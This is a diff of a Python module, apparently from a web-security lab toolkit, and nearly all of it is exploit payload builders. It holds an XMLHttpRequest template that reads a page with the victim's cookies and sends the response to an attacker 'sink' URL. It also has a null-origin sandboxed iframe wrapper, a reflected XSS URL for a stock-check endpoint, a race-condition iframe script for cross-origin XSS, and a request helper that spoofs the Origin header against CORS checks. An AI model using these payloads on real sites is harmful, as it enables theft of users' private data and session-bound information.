@@ -1,64 +1,59 @@
 from __future__ import annotations
 
-from dataclasses import dataclass
-from typing import Callable
+import json
+from pathlib import Path
 
-_XHR = (
+import httpx
+
+from ..client import Target
+
+_DATA = Path(__file__).parent / "data"
+
+XHR = (
     "var xhr=new XMLHttpRequest();"
     "xhr.onload=function(){{location='{sink}?key='+encodeURIComponent(this.responseText)}};"
     "xhr.open('GET','{target}',true);"
     "xhr.withCredentials=true;"
     "xhr.send();"
 )
-_SCRIPT = "<script>{js}</script>"
-_IFRAME = '<iframe sandbox="allow-scripts allow-top-navigation allow-forms" srcdoc="{doc}"></iframe>'
+SCRIPT = "<script>{js}</script>"
+IFRAME = '<iframe sandbox="allow-scripts allow-top-navigation allow-forms" srcdoc="{doc}"></iframe>'
+STOCK = "http://stock.{host}/?productId=4<script>{js}%3c/script>&storeId=1"
+RACE = """<script>
+    var xss = "{xss}";
+    if (window == top && location.search == '?race') {{
+        var f = document.createElement('iframe');
+        f.src = '/exploit?a';
+        document.documentElement.appendChild(f);
+        onload = function() {{
+            setTimeout(function() {{
+                f.onload = function() {{
+                    f.onload = null;
+                    location = xss;
+                    f.contentWindow.history.back();
+                }};
+                f.contentWindow.location = '/exploit?b';
+            }}, 50);
+        }};
+    }} else if (window == top) {{
+        var w = window.open(xss);
+        setTimeout(function() {{ w.location = '/exploit?race'; }}, 3000);
+    }}
+</script>"""
 
 
-@dataclass
-class Env:
-    lab: str
-    exploit: str
-    session: str | None = None
-    path: str = "/accountDetails"
-    sink: str | None = None
-    deliver: bool = True
-
-    @property
-    def target(self) -> str:
-        return self.lab.rstrip("/") + self.path
-
-    @property
-    def log(self) -> str:
-        return self.sink if self.sink is not None else self.exploit.rstrip("/") + "/log"
+def load(name: str) -> list[str]:
+    return json.loads((_DATA / f"{name}.json").read_text())
 
 
-def exfil_js(env: Env) -> str:
-    return _XHR.format(sink=env.log, target=env.target)
+def exfil(target: str, sink: str) -> str:
+    return XHR.format(target=target, sink=sink)
 
 
-def _reflect(env: Env) -> str:
-    return _SCRIPT.format(js=exfil_js(env))
+def null_doc(js: str) -> str:
+    return IFRAME.format(doc=SCRIPT.format(js=js).replace('"', "&quot;"))
 
 
-def _null(env: Env) -> str:
-    doc = _SCRIPT.format(js=exfil_js(env)).replace('"', "&quot;")
-    return _IFRAME.format(doc=doc)
-
-
-@dataclass
-class Vector:
-    name: str
-    build: Callable[[Env], str]
-
-
-REFLECT = Vector(
-    "reflect",
-    _reflect,
-)
-NULL = Vector(
-    "null",
-    _null,
-)
-
-CANDIDATES = [REFLECT, NULL]
-BY_NAME = {v.name: v for v in CANDIDATES}
+def send(url: str, path: str, spoof: str, *, session: str | None = None) -> httpx.Response:
+    with Target.from_url(url, session=session) as t:
+        return t.get(path, headers={"Origin": spoof})
